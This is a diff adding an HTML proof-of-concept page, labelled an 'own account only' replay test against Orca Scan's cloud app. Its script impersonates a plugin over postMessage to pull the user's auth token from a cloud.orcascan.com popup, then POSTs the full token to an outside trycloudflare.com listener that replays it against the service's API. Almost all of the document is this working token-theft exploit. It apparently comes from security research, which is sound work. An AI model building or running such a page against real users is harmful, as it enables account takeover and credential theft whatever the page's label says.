@@ -1,0 +1,44 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Orca replay test (own account only)</title>
+<h1>Orca server-side replay test — own account only</h1>
+<p>Click: opens cloud.orcascan.com popup, registers as fake plugin, getAppInfo,
+sends the received own-account token to our one-shot listener, which replays it
+server-side against api.orcascan.com read-only endpoints. Log shows masked only.</p>
+<button id="go">Run replay test</button>
+<pre id="log"></pre>
+<script>
+const LISTENER = 'https://enclosure-clarity-facilitate-letter.trycloudflare.com/sWyjAyy3RGV8foSHxxI7l6thwlc1PN3W';
+const log = m => document.getElementById('log').textContent += m + "\n";
+let popup=null, registered=false, calls=0, sent=false;
+window.addEventListener('message', async e => {
+  if (e.origin !== 'https://cloud.orcascan.com') return;
+  const d = e.data || {};
+  const token = d.payload && d.payload.token;
+  if (d._registered) { registered=true; log('REGISTERED as fake plugin'); call(); }
+  if (token && !sent) {
+    sent = true;
+    log('TOKEN RECEIVED len=' + token.length + ' masked=' + token.slice(0,4) + '...' + token.slice(-4));
+    try {
+      const r = await fetch(LISTENER, {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({token})});
+      log('LISTENER status=' + r.status);
+      log('REPLAY RESULT ' + (await r.text()));
+    } catch(err) { log('LISTENER fetch error ' + err); }
+  }
+});
+function call(){
+  if (calls++ > 5 || sent) return;
+  popup.postMessage({_call:'getAppInfo', args:[], originId:'poc-replay', _requestId:'req_'+calls}, '*');
+  log('sent getAppInfo #' + calls);
+  setTimeout(call, 3000);
+}
+document.getElementById('go').onclick = () => {
+  popup = window.open('https://cloud.orcascan.com/', 'orca-replay');
+  log('popup opened; registering...');
+  const iv = setInterval(() => {
+    if (registered) { clearInterval(iv); return; }
+    popup.postMessage({_register:true, originId:'poc-replay'}, '*');
+    log('sent _register');
+  }, 2000);
+};
+</script>
